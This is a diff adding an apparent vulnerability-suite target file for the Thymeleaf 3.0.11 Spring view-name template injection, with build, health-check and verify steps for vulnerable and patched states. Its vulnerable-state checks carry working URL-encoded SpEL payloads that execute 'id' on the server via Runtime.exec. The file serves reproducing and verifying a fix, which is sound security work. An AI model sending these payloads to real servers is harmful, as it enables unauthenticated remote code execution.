@@ -1,0 +1,85 @@
+apiVersion: vulnsuite/v1
+kind: Target
+
+metadata:
+  id: thymeleaf-3.0.11-view-name-template-injection
+  summary: "Thymeleaf's Spring integration treats a view name that contains '::' as a fragment expression and preprocesses any '__${...}__' part of it as SpringEL. When a controller builds the view name from request data, or returns void so the request path becomes the view name, an anonymous request carrying '__${...}__::x' in that value has its expression evaluated on the server, which is remote code execution (shown by running 'id' and reading its output in the template resolution error)."
+  vuln_refs: [VS-VULN-THYMELEAF-VIEW-NAME-TEMPLATE-INJECTION]
+  cwe: [CWE-917, CWE-94]
+  severity: critical
+  class: [vuln]
+  tags: [thymeleaf, spring, spring-boot, spring-mvc, java, tomcat, ssti, spel, rce, unauth, build-from-source]
+  references:
+    - https://github.com/veracode-research/spring-view-manipulation
+    - https://www.veracode.com/blog/secure-development/spring-view-manipulation-vulnerability
+    - https://www.thymeleaf.org/releasenotes.html#thymeleaf-3.0.12
+    - https://github.com/thymeleaf/thymeleaf-spring/issues/241
+    - https://github.com/thymeleaf/thymeleaf/issues/809
+  maintainer: ruzfi
+  added: "2026-12-25"
+  fidelity: real
+  detection: custom-only
+  verified_on:
+    date: "2026-12-25"
+    vulnsuite: v0.9.4
+    host: linux/arm64
+    states: [vulnerable, patched]
+
+base:
+  kind: build
+  context: src
+  dockerfile: Dockerfile
+
+service:
+  ports:
+    - { container: 8080, protocol: http }
+  healthcheck:
+    http: { path: /, status: 200 }
+    timeout: 180s
+
+states:
+  vulnerable:
+    verify:
+      - http:
+          path: "/path?lang=de"
+          status: 200
+          body_matches: "<h1>Willkommen im Portal</h1>"
+      - http:
+          path: "/doc/readme"
+          status: 200
+          body_matches: "<h1>Portal readme</h1>"
+      - http:
+          raw_path: "/path?lang=__%24%7Bnew%20java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(%22id%22).getInputStream()).next()%7D__%3A%3A.x"
+          status: 500
+          body_matches: "Error resolving template \\[user/uid=1001\\(welcome\\)\\]"
+      - http:
+          raw_path: "/doc/__%24%7Bnew%20java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(%22id%22).getInputStream()).next()%7D__%3A%3Ax.y"
+          status: 500
+          body_matches: "Error resolving template \\[doc/uid=1001\\(welcome\\)\\]"
+  patched:
+    overlay:
+      - { src: files/patched/THYMELEAF_VERSION, dest: THYMELEAF_VERSION }
+    verify:
+      - http:
+          path: "/path?lang=de"
+          status: 200
+          body_matches: "<h1>Willkommen im Portal</h1>"
+      - http:
+          path: "/doc/readme"
+          status: 200
+          body_matches: "<h1>Portal readme</h1>"
+      - http:
+          raw_path: "/path?lang=__%24%7Bnew%20java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(%22id%22).getInputStream()).next()%7D__%3A%3A.x"
+          status: 500
+          body_matches: "Invalid template name specification: 'user/__\\$\\{new java\\.util\\.Scanner"
+          body_absent: "uid=1001"
+      - http:
+          raw_path: "/doc/__%24%7Bnew%20java.util.Scanner(T(java.lang.Runtime).getRuntime().exec(%22id%22).getInputStream()).next()%7D__%3A%3Ax.y"
+          status: 500
+          body_matches: "View name is an executable expression, and it is present in a literal manner in request path or parameters, which is forbidden for security reasons"
+          body_absent: "uid=1001"
+      - exec:
+          run: "id"
+          expect_exit: 0
+          stdout_matches: "^uid=1001\\(welcome\\)"
+          timeout: 15
